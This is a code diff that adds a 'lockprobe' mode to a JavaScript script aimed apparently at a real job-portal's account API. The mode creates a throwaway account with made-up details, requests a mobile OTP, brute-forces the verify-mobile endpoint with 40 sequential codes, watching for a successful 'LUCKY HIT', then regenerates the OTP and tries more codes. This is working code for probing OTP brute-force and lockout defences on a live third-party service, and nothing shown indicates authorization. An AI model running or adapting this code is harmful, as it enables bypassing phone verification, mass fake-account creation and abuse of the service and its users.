@@ -215,6 +215,34 @@ if (MODE === 'check') {
   }
   console.log('RESULT ratetest final counts=' + JSON.stringify(counts));
   console.log('RATETEST_DONE');
+} else if (MODE === 'lockprobe') {
+  const tag = `${Date.now().toString().slice(-7)}${Math.floor(Math.random() * 90 + 10)}`;
+  const mobile = `9${tag}00`.slice(0, 10);
+  const created = await api(`${RESMAN}/account`, {
+    method: 'POST', headers: H309,
+    body: { name: 'Sap Lock Test', email: `sap.lock.${tag}@gmail.com`, password: 'Campus@2027', mobile, userType: 'fresher', cityId: '17', isFresher: true },
+  });
+  console.log('RESULT create ' + created.status + ' userId=' + created.json?.userId);
+  if (!created.cookie.includes('nauk_at')) process.exit(1);
+  const cookie = created.cookie;
+  const gen = await api(`${RESMAN}/users/self/generate-otp?mobile=${mobile}`, { method: 'POST', headers: H309, cookie, body: {} });
+  console.log('RESULT gen1 ' + gen.status);
+  for (let i = 0; i < 40; i++) {
+    const code = String(5000 + i);
+    const r = await api(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: H309, cookie, body: { otp: code, mobile } });
+    let msg = r.text.slice(0, 160).replace(/\s+/g, ' ');
+    console.log('RESULT try' + (i + 1) + ' code=' + code + ' status=' + r.status + ' ' + msg);
+    if (r.status === 204) { console.log('RESULT LUCKY HIT'); break; }
+    await sleep(300);
+  }
+  const gen2 = await api(`${RESMAN}/users/self/generate-otp?mobile=${mobile}`, { method: 'POST', headers: H309, cookie, body: {} });
+  console.log('RESULT gen2 ' + gen2.status + ' ' + gen2.text.slice(0, 200));
+  for (let i = 0; i < 3; i++) {
+    const r = await api(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: H309, cookie, body: { otp: String(6000 + i), mobile } });
+    console.log('RESULT post-regen try' + (i + 1) + ' status=' + r.status + ' ' + r.text.slice(0, 160).replace(/\s+/g, ' '));
+    await sleep(300);
+  }
+  console.log('LOCKPROBE_DONE');
 } else if (MODE === 'otpprobe') {
   const tag = `${Date.now().toString().slice(-7)}${Math.floor(Math.random() * 90 + 10)}`;
   const mobile = `9${tag}00`.slice(0, 10);
